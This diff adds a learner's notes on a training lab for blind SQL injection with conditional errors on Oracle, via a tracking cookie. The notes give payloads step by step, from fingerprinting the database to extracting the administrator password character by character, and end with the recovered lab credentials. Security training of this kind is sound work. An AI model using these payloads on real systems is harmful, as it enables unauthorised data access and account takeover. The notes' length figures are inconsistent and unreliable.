@@ -1,0 +1,52 @@
+Lab: Blind SQL injection with conditional errors
+
+vulnerable parameter = tracking cookie
+
+Goal :
+- output the administrator password
+- log in as administrator user
+
+Analysis : 
+
+1. prove tha paramemter in vulnerable
+
+' || (select '' from dual) || ' -> oracle database :
+
+' || (select '' from dualasfbdsbnsfn) || ' -> Error
+
+2. Confirm that the users table exist in database :
+
+' || (select '' from users where rownum =1) || ' -> users table exists 
+
+3. confirm that the administrator user exists in the users database :
+
+' || (select '' from users where username = 'administrator') || ' -> administrator exists in users database
+
+' || (select CASE  WHEN (1=0) THEN TO_CHAR(1/0) ELSE '' END FROM dual) || ' 
+
+' || (select CASE  WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator') || ' -> Internal server errir -> administrator exists
+
+' || (select CASE  WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='assrgsrsrfbsfb') || ' -> 200 OK -> user does not exists in database
+
+4. determine the lenght of password :
+
+' || (select CASE  WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator' and LENGTH(password)>1) || ' -> Internal Server Error -> password is greater than 1 
+
+' || (select CASE  WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator' and LENGTH(password)>19) || ' 
+
+-> 200 response at 50 -> password is less than 50
+->20 characters
+
+5. Output the adminstrator password
+
+' || (select CASE  WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator' and substr(password,1,1)='a') || '
+
+-> 200 OK -> a is not first character of the password 
+-> Internal server error -> x is first character of the password 
+
+
+username = administrator
+password = bx2sddbqt9dmjedmul1
+
+
+
